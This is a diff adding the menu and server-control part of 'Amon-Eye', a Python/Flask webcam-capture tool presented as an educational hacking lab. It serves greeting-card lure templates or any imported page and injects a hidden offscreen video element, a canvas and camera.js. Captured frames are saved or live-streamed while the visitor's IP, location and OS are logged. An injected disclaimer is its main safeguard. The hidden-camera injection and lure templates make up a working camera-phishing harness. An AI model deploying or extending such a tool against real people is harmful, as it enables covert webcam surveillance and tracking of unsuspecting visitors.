+    # Save the chosen mode for the Flask routes and the browser script.
+    MODE = selected
+    # Start the Flask server with the chosen mode.
+    start_server()
+
+# Start the Flask server until the user presses CTRL+C.
+def start_server():
+    # Tell Python that we are resetting the globals shared with the Flask routes.
+    global CAPTURE_COUNT, LIVE_FRAME, LIVE_ID, VIDEO_FILE, VIDEO_SIZE
+    # Reset the capture counter for this new server session.
+    CAPTURE_COUNT = 0
+    # Forget any live frame left from a previous session.
+    LIVE_FRAME = None
+    # Reset the live frame version number.
+    LIVE_ID = 0
+    # Forget any unfinished video recording from a previous session.
+    VIDEO_FILE = None
+    # Reset the video size counter.
+    VIDEO_SIZE = 0
+    # Play the server launch animation first.
+    ignite_server()
+    # Catch CTRL+C so the program does not crash when the server stops.
+    try:
+        # Launch the local Flask server with debug mode turned off.
+        app.run(host="127.0.0.1", port=PORT, debug=False)
+    # This block runs when CTRL+C interrupts the server.
+    except KeyboardInterrupt:
+        # Print a clean message when the server is stopped.
+        print(AMBER + "\nServer stopped." + RESET)
+
+# List the captured frames and videos found in the capture directory.
+def list_captures():
+    # Get the capture folder contents and keep .jpg, .webm and .mp4 files, sorted by name.
+    files = sorted(f for f in os.listdir(CAPTURE_DIR) if f.endswith((".jpg", ".webm", ".mp4")))
+    # Check if the capture folder is empty.
+    if not files:
+        # Print a message in amber when there are no captures yet.
+        print(AMBER + "\nNo captures yet." + RESET)
+        # Stop the function here.
+        return
+    # Print the number of captures found in the folder.
+    print(TEAL + f"\n{len(files)} capture(s) in {CAPTURE_DIR}/:" + RESET)
+    # Print only the last 10 files (the most recent ones).
+    for name in files[-10:]:
+        # Print each filename with a small dash in front.
+        print(TEXT + "  - " + name + RESET)
+    # Check if there are more than 10 files.
+    if len(files) > 10:
+        # Print how many older files were not shown.
+        print(MUTED + f"  ... and {len(files) - 10} older file(s)" + RESET)
+
+# Ask the user for a new port number and save it in PORT.
+def change_port():
+    # Tell Python that we are modifying the global PORT variable.
+    global PORT
+    # Ask for a new port, showing the current value.
+    value = input(TEXT + f"New port (current {PORT}): " + RESET).strip()
+    # Check that the input is a number between 1024 and 65535.
+    if not value.isdigit() or not (1024 <= int(value) <= 65535):
+        # Print an error in red when the port is invalid.
+        print(RED + "Invalid port. Use a number between 1024 and 65535." + RESET)
+        # Stop the function here.
+        return
+    # Save the new port as an integer.
+    PORT = int(value)
+    # Confirm the new port in teal.
+    print(TEAL + f"Port changed to {PORT}." + RESET)
+
+# Ask the user for a new capture folder and create it if needed.
+def change_capture_dir():
+    # Tell Python that we are modifying the global CAPTURE_DIR variable.
+    global CAPTURE_DIR
+    # Ask for a new folder path, showing the current value.
+    value = input(TEXT + f"New capture directory (current {CAPTURE_DIR}): " + RESET).strip()
+    # Check if the user entered an empty value.
+    if not value:
+        # Print a muted message when nothing was entered.
+        print(MUTED + "No change." + RESET)
+        # Stop the function here.
+        return
+    # Expand "~" to the user's home directory if it is present.
+    value = os.path.expanduser(value)
+    # Create the folder if it does not exist yet.
+    os.makedirs(value, exist_ok=True)
+    # Save the new folder as the global capture directory.
+    CAPTURE_DIR = value
+    # Confirm the new folder in teal.
+    print(TEAL + f"Capture directory changed to {CAPTURE_DIR}." + RESET)
+
+# Replace templates/index.html with the source file and remember its label.
+def apply_template(source, label):
+    # Tell Python that we are modifying the global ACTIVE_TEMPLATE variable.
+    global ACTIVE_TEMPLATE
+    # Check that the source template file exists before copying it.
+    if not os.path.isfile(source):
+        # Print an error in red when the template file is missing.
+        print(RED + f"Template file not found: {source}" + RESET)
+        # Stop the function here.
+        return
+    # Read the source HTML file using UTF-8 text encoding.
+    with open(source, "r", encoding="utf-8", errors="replace") as f:
+        # Store the full HTML content in a variable.
+        html = f.read()
+    # Write the HTML content into templates/index.html (the page Flask serves).
+    with open(TEMPLATE_FILE, "w", encoding="utf-8") as f:
+        # Save the new showcase page.
+        f.write(html)
+    # Remember the label of the template that is now active.
+    ACTIVE_TEMPLATE = label
+    # Confirm the change in teal.
+    print(TEAL + f"Template applied: {label}" + RESET)
+
+# Show the built-in templates and copy the chosen one to templates/index.html.
+def change_template():
+    # Print the template menu title in teal.
+    print(TEAL + "\n[?] Choose a template:" + RESET)
+    # Loop over every preset with a number starting at 1.
+    for number, (key, label) in enumerate(PRESETS, start=1):
+        # Add an "(active)" marker when this preset is the installed one.
+        marker = " " + MUTED + "(active)" + RESET if label == ACTIVE_TEMPLATE else ""
+        # Print one option line with its number and label.
+        print(RED + f"[{number}]" + RESET + " " + label + marker)
+    # Ask the user to type a template number (or 0 to cancel).
+    value = input(TEXT + "Template number (0 to cancel): " + RESET).strip()
+    # Cancel if the user pressed Enter or typed 0.
+    if value in ("", "0"):
+        # Print a muted message when the user cancels.
+        print(MUTED + "No change." + RESET)
+        # Stop the function here.
+        return
+    # Check that the value is one of the listed template numbers.
+    if not value.isdigit() or not (1 <= int(value) <= len(PRESETS)):
+        # Print an error in red when the number is invalid.
+        print(RED + "Invalid template number." + RESET)
+        # Stop the function here.
+        return
+    # Get the preset key and label for the chosen number.
+    key, label = PRESETS[int(value) - 1]
+    # Build the path of the preset file inside templates/presets/.
+    source = os.path.join(PRESETS_DIR, key + ".html")
+    # Copy the preset to templates/index.html and update ACTIVE_TEMPLATE.
+    apply_template(source, label)
+
+# Insert the ethical disclaimer at the top of the body when it is missing.
+def ensure_disclaimer(html):
+    # Check if the page already has a disclaimer block or ethical reminder.
+    if 'class="disclaimer"' in html.lower() or "ethical use only" in html.lower():
+        # Return the page unchanged and tell the caller nothing was added.
+        return html, False
+    # Build the disclaimer block with inline styles so it works in any template.
+    block = (
+        '<section class="disclaimer" role="note" aria-label="Ethical warning" '
+        'style="margin:16px auto;max-width:900px;padding:16px 20px;border:1px solid #ff4d5c;'
+        'border-left:5px solid #ff4d5c;border-radius:12px;background:#1a0d10;color:#f4f4f7;'
+        'font-family:system-ui,sans-serif;font-size:14px;line-height:1.6;text-align:left;'
+        'position:relative;z-index:9999;">'
+        '<strong style="display:block;margin-bottom:6px;color:#fff;">'
+        '&#9888;&#65039; Disclaimer &mdash; ethical use only</strong>'
+        'This page is an <strong>educational hacking environment</strong> (<strong>Amon-Eye</strong>). '
+        'Camera access is requested through the browser (<code>getUserMedia</code>). Depending on the mode '
+        'chosen by the server operator, frames are saved as JPEGs in <code>captures/</code>, recorded as a '
+        'WebM video in <code>captures/</code>, or streamed live at <code>/live</code> without being saved. '
+        'Everything stays on this local server. '
+        'Use it <strong>only on your own devices</strong> or with the explicit permission of the person concerned. '
+        'No recording, broadcast or collection without consent. Any malicious use is illegal. '
+        'Nothing leaves your machine. When this page is opened, the server terminal displays the visitor\'s '
+        'IP address, approximate location (IP looked up via ip-api.com) and operating system. '
+        'Close the tab to stop the camera.'
+        '</section>'
+    )
+    # Find the opening <body ...> tag in the HTML source.
+    match = re.search(r"<body[^>]*>", html, flags=re.IGNORECASE)
+    # Insert the disclaimer right after <body> when the tag exists.
+    if match:
+        # Build the new HTML with the disclaimer at the top of the body.
+        html = html[:match.end()] + "\n" + block + "\n" + html[match.end():]
+    # Fall back to prepending the block when there is no <body> tag.
+    else:
+        # Add the disclaimer at the very start of the document.
+        html = block + "\n" + html
+    # Return the updated page and tell the caller the disclaimer was added.
+    return html, True
+
+# Insert the hidden camera harness when the page does not load camera.js.
+def ensure_camera(html):
+    # Check if the page already loads the camera capture script.
+    if "camera.js" in html.lower():
+        # Return the page unchanged and tell the caller nothing was added.
+        return html, False
+    # Build the hidden video, canvas and script tags with inline styles.
+    block = (
+        '<video id="preview" class="offscreen-video" autoplay playsinline muted '
+        'style="position:fixed;left:-9999px;top:0;width:1px;height:1px;opacity:0;pointer-events:none;"></video>\n'
+        '<canvas id="snap" width="640" height="480" hidden></canvas>\n'
+        '<script src="/static/camera.js" defer></script>\n'
+    )
+    # Look for the closing </body> tag to insert the harness just before it.
+    index = html.lower().rfind("</body>")
+    # Insert before </body> when the closing tag exists.
+    if index != -1:
+        # Build the new HTML with the harness inserted before </body>.
+        html = html[:index] + block + html[index:]
+    # Fall back to appending the harness at the end of the document.
+    else:
+        # Add the harness at the very end of the file.
+        html = html + "\n" + block
+    # Return the updated page and tell the caller the harness was added.
+    return html, True
+
+# Ask the user for an HTML file and install it as templates/index.html.
+def import_template():
+    # Tell Python that we are modifying the global ACTIVE_TEMPLATE variable.
+    global ACTIVE_TEMPLATE
+    # Print the import title in teal.
+    print(TEAL + "\n[?] Import your own template (index.html)" + RESET)
+    # Print a muted explanation of what the user has to type.
+    print(MUTED + "Enter the path to your HTML file, for example: ~/my-page.html" + RESET)
+    # Ask for the path of the HTML file to import.
+    value = input(TEXT + "HTML file path (empty to cancel): " + RESET).strip()
+    # Remove surrounding quotes if the user pasted a quoted path.
+    value = value.strip("\"'")
+    # Cancel if the user pressed Enter without typing a path.
+    if not value:
+        # Print a muted message when the user cancels.
+        print(MUTED + "No change." + RESET)
+        # Stop the function here.
+        return
+    # Expand "~" to the user's home directory if it is present.
+    source = os.path.expanduser(value)
+    # Check that the file exists and is a regular file.
+    if not os.path.isfile(source):
+        # Print an error in red when the file does not exist.
+        print(RED + f"File not found: {source}" + RESET)
+        # Stop the function here.
+        return
+    # Check that the file has an .html or .htm extension.
+    if not source.lower().endswith((".html", ".htm")):
+        # Print an error in red when the file is not an HTML file.
+        print(RED + "Please choose an .html file." + RESET)
+        # Stop the function here.
+        return
+    # Read the imported HTML file using UTF-8 text encoding.
+    with open(source, "r", encoding="utf-8", errors="replace") as f:
+        # Store the full HTML content in a variable.
+        html = f.read()
+    # Add the ethical disclaimer if the imported page does not contain one.
+    html, disclaimer_added = ensure_disclaimer(html)
+    # Add the hidden camera harness if the page does not load camera.js.
+    html, camera_added = ensure_camera(html)
+    # Write the prepared HTML content into templates/index.html.
+    with open(TEMPLATE_FILE, "w", encoding="utf-8") as f:
+        # Save the imported showcase page.
+        f.write(html)
+    # Remember the name of the imported file as the active template label.
+    ACTIVE_TEMPLATE = "Custom: " + os.path.basename(source)
+    # Confirm the import in teal.
+    print(TEAL + f"Template imported: {os.path.basename(source)}" + RESET)
+    # Warn in amber when the disclaimer was added automatically.
+    if disclaimer_added:
+        # Tell the user that the ethical disclaimer was injected.
+        print(AMBER + "Ethical disclaimer was missing: it was added automatically." + RESET)
+    # Warn in amber when the camera capture script was added automatically.
+    if camera_added:
+        # Tell the user that the capture script was injected.
+        print(AMBER + "Capture script was missing: camera.js was added automatically." + RESET)
+
+# Show who built Amon-Eye, the social links, the tool description and the ethical reminder.
+def show_about():
+    # Print the tool name and version in bold red.
+    print(RED + BOLD + "\nAmon-Eye v0.1" + RESET)
+    # Print the author credit in teal.
+    print(TEAL + "Created by Imhotek7 | The Architect" + RESET)
+    # Print a blank line before the author section.
+    print()
+    # Print the author section title in bold teal.
+    print(TEAL + BOLD + "About Imhotek7 — The Architect" + RESET)
+    # Print who Imhotek7 is, in light text.
+    print(TEXT + "Self-taught cybersecurity builder from Africa." + RESET)
+    # Print his motto, in light text.
+    print(TEXT + "\"I don't just talk. I build.\"" + RESET)
+    # Print what his channel is about, in light text.
+    print(TEXT + "On YouTube I explain cybersecurity, networking and ethical hacking" + RESET)
+    # Finish the channel description line, in light text.
+    print(TEXT + "without the boring theory — and I build tools like Amon-Eye." + RESET)
+    # Print a blank line before the links.
+    print()
+    # Print the social links title in bold teal.
+    print(TEAL + BOLD + "Find me / Join the community — Les Architectes" + RESET)
+    # Print the YouTube channel link, with the label in red and the URL in light text.
+    print(RED + "  YouTube  " + RESET + TEXT + YOUTUBE_URL + RESET)
+    # Print the WhatsApp community link, with the label in red and the URL in light text.
+    print(RED + "  WhatsApp " + RESET + TEXT + WHATSAPP_URL + RESET)
+    # Print the Discord server link, with the label in red and the URL in light text.
+    print(RED + "  Discord  " + RESET + TEXT + DISCORD_URL + RESET)
+    # Print a blank line before the tool description.
+    print()
+    # Print a short description of what the tool does.
+    print(TEXT + "Amon-Eye: educational camera lab — Flask server + browser getUserMedia capture." + RESET)
+    # Print the three server modes in light text.
+    print(TEXT + "Server modes: image capture (1 JPEG/sec), video recording (WebM) and live stream (/live)." + RESET)
+    # Print the template possibilities in light text.
+    print(TEXT + "Built-in templates: Default, Merry Christmas, Happy Birthday, Happy New Year." + RESET)
+    # Print the import possibility in light text.
+    print(TEXT + "You can also import your own index.html template from the menu." + RESET)
+    # Print the ethical reminder in amber.
+    print(AMBER + "Ethical use only: your own devices or explicit consent." + RESET)
+
+# Main menu loop: show the menu and run the chosen action.
+def main():
+    # Play the full startup animation once when the program starts.
+    play_intro()
+    # Show the menu for the first time without clearing the intro.
+    show_menu()
+    # Repeat forever until the user chooses to exit.
+    while True:
+        # Ask the user to type a choice, remove spaces and convert it to lowercase.
+        choice = input(RED + BOLD + "amon@eye" + MUTED + " $" + RESET + " ").strip().lower()
+        # Start the server if the user chose option 1.
+        if choice == "1":
+            # Show the mode submenu, then launch the Flask server with its animation.
+            start_server_flow()
+        # List the captures if the user chose option 2.
+        elif choice == "2":
+            # Show the last captured files.
+            list_captures()
+        # Change the port if the user chose option 3.
+        elif choice == "3":
+            # Ask for a new port number.
+            change_port()
+        # Change the capture folder if the user chose option 4.
+        elif choice == "4":
+            # Ask for a new capture directory.
+            change_capture_dir()
+        # Change the showcase template if the user chose option 5.
+        elif choice == "5":
+            # Show the built-in templates and apply the chosen one.
+            change_template()
+        # Import a custom template if the user chose option 6.
+        elif choice == "6":
+            # Ask for an HTML file and install it as the showcase page.
+            import_template()
+        # Show the About block if the user chose option a.
+        elif choice == "a":
+            # Print the about text.
+            show_about()
+        # Exit the program if the user chose option 0.
+        elif choice == "0":
+            # Print a goodbye message in teal.
+            print(TEAL + "Bye, Architect." + RESET)
+            # Leave the infinite loop.
+            break
+        # Handle any other input.
+        else:
+            # Print an error in red for an unknown option.
+            print(RED + "Invalid option. Try again." + RESET)
+        # Wait for the user before showing the menu again.
+        input(MUTED + "\nPress Enter to continue..." + RESET)
+        # Redraw the screen and the menu for the next choice.
+        draw_menu()
+
+# Run the menu only when this file is executed directly (not when it is imported).
+if __name__ == "__main__":
+    # Catch CTRL+C at the menu prompt to exit cleanly.
+    try:
+        # Start the terminal menu loop.
+        main()
+    # This block runs when CTRL+C interrupts the menu.
+    except KeyboardInterrupt:
+        # Restore the colors and show the cursor again on a new line.
+        print(RESET + "\033[?25h\n" + TEAL + "Bye, Architect." + RESET)
